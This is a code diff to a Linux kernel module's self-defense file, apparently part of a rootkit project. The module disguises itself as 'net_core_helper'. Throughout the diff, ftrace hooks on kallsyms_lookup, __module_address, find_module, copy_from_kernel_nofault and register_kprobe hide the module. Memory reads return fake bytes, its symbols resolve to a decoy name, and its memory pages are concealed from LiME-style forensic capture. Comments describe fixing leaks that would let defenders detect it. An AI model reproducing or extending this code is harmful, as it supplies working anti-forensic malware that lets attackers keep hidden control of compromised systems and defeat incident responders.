@@ -6,6 +6,7 @@ Initial and poop version of singularity selfdefense.c module
 #include "../include/core.h"
 #include "../ftrace/ftrace_helper.h"
 #include "../include/selfdefense.h"
+#include "../include/hide_module.h"
 
 #define PROLOGUE_SNAP  64
 #define MAX_SNAPS      512
@@ -19,14 +20,63 @@ static struct sd_snap snaps[MAX_SNAPS];
 static int            nsnaps = 0;
 static DEFINE_SPINLOCK(sd_lock);
 
+/* v6 F3.1: module text range for nch_self() — replaces within_module()
+ * (which goes through mod_tree; we want mod_tree removal later without
+ * breaking our own hooks). Filled once at selfdefense_init. */
+static unsigned long nch_text_start = 0;
+static unsigned long nch_text_end = 0;
+
+bool notrace nch_self(unsigned long addr)
+{
+    return addr >= nch_text_start && addr < nch_text_end;
+}
+
+/* v6 F3.1: call this FIRST in module init — before any ftrace hook is
+ * installed — so nch_self() is correct from the very first hook tick. */
+notrace void sd_init_self_range(void)
+{
+    /* v7 audit fix: nch_self() replaced within_module(), which covered
+     * EVERY module section. Restricting the range to MOD_TEXT only made
+     * data/bss/rodata addresses fall through: __module_address (via our
+     * own hook) and copy_from_kernel_nofault answered with the REAL
+     * module/bytes for those addresses — a direct leak of the hidden
+     * module. Cover all sections instead. */
+#if defined(NCH_HAVE_MOD_MEM)
+    {
+        enum mod_mem_type s;
+        unsigned long lo = ~0UL, hi = 0;
+        for (s = 0; s < MOD_MEM_NUM_TYPES; s++) {
+            unsigned long b = (unsigned long)THIS_MODULE->mem[s].base;
+            unsigned long z = (unsigned long)THIS_MODULE->mem[s].size;
+            if (!b || !z)
+                continue;
+            if (b < lo)
+                lo = b;
+            if (b + z > hi)
+                hi = b + z;
+        }
+        nch_text_start = lo;
+        nch_text_end   = hi;
+    }
+#else
+    nch_text_start = NCH_TEXT_BASE(THIS_MODULE);
+    nch_text_end   = nch_text_start + (unsigned long)NCH_TEXT_SIZE(THIS_MODULE);
+#endif
+}
+
 notrace void sd_protect_symbol(const char *symname)
 {
-    unsigned long addr;
+    unsigned long addr = (unsigned long)resolve_sym(symname);
+    if (addr)
+        sd_protect_addr(addr);
+}
+
+notrace void sd_protect_addr(unsigned long addr)
+{
     unsigned long flags;
     struct sd_snap *s;
     int i;
 
-    addr = (unsigned long)resolve_sym(symname);
     if (!addr)
         return;
 
@@ -68,7 +118,7 @@ static notrace int hook_register_kprobe(struct kprobe *p)
     if (!p)
         return orig_register_kprobe(p);
 
-    if (within_module((unsigned long)__builtin_return_address(0), THIS_MODULE)) {
+    if (nch_self((unsigned long)__builtin_return_address(0))) {
         saved          = p->symbol_name;
         p->symbol_name = NULL;
         ret = orig_register_kprobe(p);
@@ -91,9 +141,15 @@ static void notrace kprobe_ftrace_thunk(unsigned long ip,
                                         struct ftrace_ops *ops,
                                         struct ftrace_regs *fregs)
 {
-    if (!within_module(parent_ip, THIS_MODULE))
+    if (!nch_self(parent_ip)) {
+#if LINUX_VERSION_CODE >= 394240
         ftrace_regs_set_instruction_pointer(fregs,
             (unsigned long)hook_register_kprobe);
+#else
+        struct pt_regs *__r = ftrace_get_regs(fregs);
+        __r->ip = (unsigned long)hook_register_kprobe;
+#endif
+    }
 }
 
 notrace int sd_bootstrap_kprobe_hook(void)
@@ -102,6 +158,12 @@ notrace int sd_bootstrap_kprobe_hook(void)
     int err;
 
     orig_register_kprobe = (int (*)(struct kprobe *))addr;
+
+    /* Snapshot BEFORE ftrace patches the fentry site — resolve_sym()
+     * cannot be used here (it registers a kprobe through this very
+     * function while our hook is half-installed). */
+    sd_protect_addr(addr);
+
     kprobe_hook_ops.func = kprobe_ftrace_thunk;
 
     err = ftrace_set_filter_ip(&kprobe_hook_ops, addr, 0, 0);
@@ -133,7 +195,7 @@ static notrace long hook_copy_from_kernel_nofault(void *dst, const void *src,
     unsigned long addr = (unsigned long)src;
     const u8 *snap;
 
-    if (within_module(addr, THIS_MODULE)) {
+    if (nch_self(addr)) {
         snap = sd_find_snap(addr, size);
         if (snap && dst) { memcpy(dst, snap, size); return 0; }
         if (dst) memset(dst, 0x90, size);
@@ -157,7 +219,7 @@ struct sd_filter { ksym_cb_t fn; void *data; };
 static notrace int sd_ksym_cb(void *data, const char *name, unsigned long addr)
 {
     struct sd_filter *f = data;
-    if (within_module(addr, THIS_MODULE))
+    if (nch_self(addr))
         return 0;
     return f->fn(f->data, name, addr);
 }
@@ -172,17 +234,51 @@ static struct module *(*orig_module_address)(unsigned long addr);
 
 static notrace struct module *hook_module_address(unsigned long addr)
 {
-    if (within_module(addr, THIS_MODULE))
+    if (nch_self(addr))
         return NULL;
 
     return orig_module_address(addr);
+}
+
+/* v6.11: tracefs integrity. t_show() -> print_rec() -> kallsyms_lookup()
+ * for OUR ips fails twice: we are off the module list (so
+ * __module_address returns NULL by our own hook) AND core kallsyms has
+ * no entry. print_rec() then returns -1, and seq_file aborts the whole
+ * enabled_functions dump → "empty file" + WARN_ON_ONCE in t_show.
+ * Answer with a neutral, plausible symbol name instead of NULL. */
+static const char *(*orig_kallsyms_lookup)(unsigned long addr,
+                                          unsigned long *symbolsize,
+                                          unsigned long *offset,
+                                          char **modname, char *namebuf);
+
+static notrace const char *
+hook_kallsyms_lookup(unsigned long addr, unsigned long *symbolsize,
+                     unsigned long *offset, char **modname, char *namebuf)
+{
+    if (nch_self(addr)) {
+        if (symbolsize)
+            *symbolsize = 0;
+        if (offset)
+            *offset = 0;
+        if (modname)
+            *modname = NULL;
+        /* neutral name — looks like an ordinary kernel helper */
+        strscpy(namebuf, "kernel_helper", KSYM_NAME_LEN);
+        return namebuf;
+    }
+    return orig_kallsyms_lookup(addr, symbolsize, offset, modname, namebuf);
 }
 
 static struct module *(*orig_find_module)(const char *name);
 
 static notrace struct module *hook_find_module(const char *name)
 {
-    if (name && strcmp(name, KBUILD_MODNAME) == 0)
+    /* v7 audit fix: this hook used to NULL our own name unconditionally,
+     * which broke delete_module(): the unhide hook re-adds our list entry,
+     * then the kernel's find_module("net_core_helper") hits this hook and
+     * gets NULL -> -ENOENT -> the module can never be unloaded. Only mask
+     * ourselves while actually hidden. */
+    if (name && strcmp(name, KBUILD_MODNAME) == 0 && module_is_hidden())
         return NULL;
     return orig_find_module(name);
 }
@@ -193,9 +289,26 @@ static notrace void sd_module_phys_range(unsigned long *phys_start,
     unsigned long va, size;
     struct page *pg;
 
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 4, 0)
-    va   = (unsigned long)THIS_MODULE->mem[MOD_TEXT].base;
-    size = THIS_MODULE->mem[MOD_TEXT].size;
+    /* v7 audit fix: same full-section coverage as sd_init_self_range().
+     * TEXT-only left our .data/.bss physical pages visible to RAM-walk
+     * (LiME-style) and /proc/iomem filters. */
+#if defined(NCH_HAVE_MOD_MEM)
+    {
+        enum mod_mem_type s;
+        unsigned long lo = ~0UL, hi = 0;
+        for (s = 0; s < MOD_MEM_NUM_TYPES; s++) {
+            unsigned long b = (unsigned long)THIS_MODULE->mem[s].base;
+            unsigned long z = (unsigned long)THIS_MODULE->mem[s].size;
+            if (!b || !z)
+                continue;
+            if (b < lo)
+                lo = b;
+            if (b + z > hi)
+                hi = b + z;
+        }
+        va = lo;
+        size = (hi > lo) ? (hi - lo) : 0;
+    }
 #else
     va   = (unsigned long)THIS_MODULE->core_layout.base;
     size = THIS_MODULE->core_layout.size;
@@ -332,7 +445,7 @@ static void sd_init_mod_pages(void)
 
     sd_mod_phys_count = 0;
 
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(6, 4, 0)
+#if LINUX_VERSION_CODE >= 393728
     {
         enum mod_mem_type s;
         for (s = 0; s < MOD_MEM_NUM_TYPES; s++) {
@@ -509,6 +622,8 @@ static void sd_copy_mc_kprobe_remove(void)
 static struct ftrace_hook sd_hooks_core[] = {
     HOOK("copy_from_kernel_nofault", hook_copy_from_kernel_nofault,
                                      &orig_copy_from_kernel_nofault),
+    HOOK("kallsyms_lookup",          hook_kallsyms_lookup,
+                                     &orig_kallsyms_lookup),
     HOOK("kallsyms_on_each_symbol",  hook_kallsyms_on_each_symbol,
                                      &orig_kallsyms_on_each_symbol),
     HOOK("__module_address",         hook_module_address,
@@ -527,6 +642,9 @@ static unsigned int sd_lime_installed = 0;
 notrace int selfdefense_init(void)
 {
     int err;
+
+    /* nch_self range is set by sd_init_self_range() in module init */
+
 
     sd_resource_lock = (rwlock_t *)resolve_sym("resource_lock");
     sd_init_mod_pages();
